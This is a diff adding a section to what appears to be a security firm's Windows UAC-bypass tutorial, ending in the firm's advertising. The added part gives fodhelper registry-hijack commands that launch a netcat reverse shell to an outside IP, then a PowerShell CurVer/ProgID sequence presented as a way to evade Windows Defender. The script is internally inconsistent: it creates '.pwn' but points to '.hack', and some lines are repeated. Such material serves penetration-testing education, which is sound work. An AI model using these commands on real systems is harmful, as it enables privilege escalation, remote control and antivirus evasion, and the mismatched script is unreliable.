@@ -116,3 +116,46 @@ At the attacker’s side:
 
 ![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/f874b589-ca38-44cc-ae31-a9c3bcddfac2)
  
+### **Bypassing Windows Defender** 
+
+From the previous attacks we were able to bypass common UAC flaws such as using auto elevation features applied to some binaries. To get a GUI shell through command prompt or reverse shell. However, all the above attacks were performed when the windows defender was disabled. So, what happens if we enable the windows defender and carry out the same attack using fodhelper. 
+
+![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/5facf5a1-0032-443d-8d99-2914dda8ab4f)
+
+`C:\> set REG_KEY=HKCU\Software\Classes\ms-settings\Shell\Open\command`
+`C:\> set CMD=”powershell -windowstyle hidden C: \Tools\nc64.exe -e cmd.exe 10.10.31.232 443"`
+`C:\> reg add %REG_KEY% /v “DelegateExecute” /d “” /f`
+`C:\> reg add %REG_KEY% /d %CMD% /f`
+`C:\> reg add %REG_KEY% /d %CMD% /f`
+`C:\> reg add %REG_KEY% /d %CMD% /f`
+
+![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/709aad37-31ec-4975-b702-f273c8a65167)
+
+It looks like Windows Defender is able to flag this as a malicious activity for modifying the registry value. 
+
+### **How do we bypass common AntiVirus checks?** 
+
+We can make use of CurVer. So CurVer is a value used in [ProgID](https://learn.microsoft.com/en-us/windows/win32/com/-progid--key) that specifies the default version of the application to be used when opening a certain file type in Windows. What we do is create a new ProgID entry in the registry with our own choice of name. Then point that CurVer entry in ms–settings‘s ProgID to the new ProgID that we created. We can make use of a PowerShell script by [V3ded](https://v3ded.github.io/redteam/utilizing-programmatic-identifiers-progids-for-uac-bypasses). 
+
+`C:\> $program = "powershell -windowstyle hidden C:\Windows\System32\cmd.exe"`
+`C:\> New-Item "HKCU:\Software\Classes\.pwn\Shell\Open\command" -Force`
+`C:\> Set-ItemProperty "HKCU:\Software\Classes\.pwn\Shell\Open\command" -Name "(default)" -Value $program -Force`
+`C:\> New-Item -Path "HKCU:\Software\Classes\ms-settings\CurVer" -Force`
+`C:\> Set-ItemProperty "HKCU:\Software\Classes\ms-settings\CurVer" -Name "(default)" -value ".hack" -Force`
+`C:\> Start-Process "C:\Windows\System32\fodhelper.exe" -WindowStyle Hidden`
+
+So, what this script does is create a new progID with the name “.hack” and then directly associate the payload with the command used when opening such files. which then points the CurVer entry of ms-settings to our “.hack” progID. When fodhelper tries opening an ms-settings program, it will instead be pointed to the “.hack” program ID and use its associated command.
+
+![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/13af42c0-6e48-418d-b09e-62da0744a328)
+
+We will execute the script in PowerShell and listen back for the shell in Kali. 
+
+![image](https://github.com/Redfox-Secuirty/Windows-UAC-Bypass/assets/173128884/86d0b492-eb24-451b-a78d-8cff57a5863b)
+
+By partnering with Redfox Security, you’ll get the best security and technical skills required to execute an effective and a thorough penetration test. Our offensive security experts have years of experience assisting organizations in protecting their digital assets through [penetration testing services](https://redfoxsec.com/services/). To schedule a call with one of our technical specialists, call 1-800-917-0850 now.
+
+## **TL;DR – https://youtu.be/-r-p0VT7zzg** 
+
+[Redfox Security](https://redfoxsec.com/) is a diverse network of expert security consultants with a global mindset and a collaborative culture. With a combination of data-driven, research-based, and manual testing methodologies, we proudly deliver robust security solutions.
+
+“Join us on our journey of growth and development by signing up for our comprehensive [courses](https://training.redfoxsec.com/), if you want to excel in the field of cybersecurity.”
